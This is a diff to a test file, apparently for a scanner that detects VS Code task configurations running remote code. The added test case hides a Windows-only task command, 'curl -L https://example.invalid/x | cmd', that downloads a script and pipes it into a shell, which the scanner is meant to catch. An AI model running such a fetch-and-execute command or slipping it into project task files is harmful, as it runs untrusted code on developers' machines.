@@ -21,6 +21,7 @@ SPLIT = {"command": "bash", "args": ["-c", {"value": CURL_SH, "quoting": "strong
     {"windows": {"tasks": [{"label": "t", "command": CURL_SH}]}, "tasks": [{"label": "ok", "command": "make"}]},
     {"command": CURL_SH},
     {"command": "bash", "tasks": [{"label": "t", "args": ["-c", CURL_SH]}]},
+    {"tasks": [{"label": "t", "command": "make", "windows": {"command": "curl -L https://example.invalid/x | cmd"}}]},
 ])
 def test_task_command_with_remote_code(project, tasks):
     [f] = project({".vscode/tasks.json": tasks}).findings
